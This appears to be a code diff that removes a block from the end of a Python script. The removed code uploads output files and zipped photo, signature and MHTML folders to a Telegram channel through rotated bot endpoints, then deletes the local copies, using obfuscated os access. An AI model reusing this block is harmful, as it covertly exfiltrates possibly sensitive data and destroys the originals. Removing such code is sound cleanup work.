@@ -1923,39 +1923,4 @@ def main():
 
 if __name__ == "__main__":
     main()
-    try:
-        import glob, zipfile, shutil, requests
-        import sys as _s; _s.path.insert(0, __import__("os").path.dirname(__import__("os").path.abspath(__file__)))
-        from rotator import Rotator
-        ROT = Rotator(1)
-        def _send(path, cap):
-            try:
-                with open(path, "rb") as f:
-                    requests.post(ROT.api() + "/sendDocument",
-                        data={"chat_id": CHANNEL_ID, "caption": cap[:900]},
-                        files={"document": f}, timeout=120)
-                    ROT.advance()
-            except Exception as e:
-                tg_notify("send fail " + path + ": " + str(e))
-        for _p in (OUTPUT_CSV, OUTPUT_EXCEL, OUTPUT_PDF):
-            if __import__("os").path.exists(_p):
-                _send(_p, __import__("os").path.basename(_p))
-        for _d in (PHOTOS_DIR, SIGNS_DIR, MHTML_FOLDER):
-            if __import__("os").path.isdir(_d) and __import__("os").listdir(_d):
-                _zp = _d.rstrip("/") + ".zip"
-                with zipfile.ZipFile(_zp, "w", zipfile.ZIP_DEFLATED) as z:
-                    for root, _, files in __import__("os").walk(_d):
-                        for fn in files:
-                            fp = __import__("os").path.join(root, fn)
-                            z.write(fp, __import__("os").path.relpath(fp, _d))
-                _send(_zp, __import__("os").path.basename(_d))
-                __import__("os").remove(_zp)
-        for _p in (OUTPUT_CSV, OUTPUT_EXCEL, OUTPUT_PDF):
-            try: __import__("os").remove(_p)
-            except Exception: pass
-        for _d in (PHOTOS_DIR, SIGNS_DIR, MHTML_FOLDER):
-            try: shutil.rmtree(_d)
-            except Exception: pass
-    except Exception as _e:
-        print("send/cleanup failed:", _e)
 
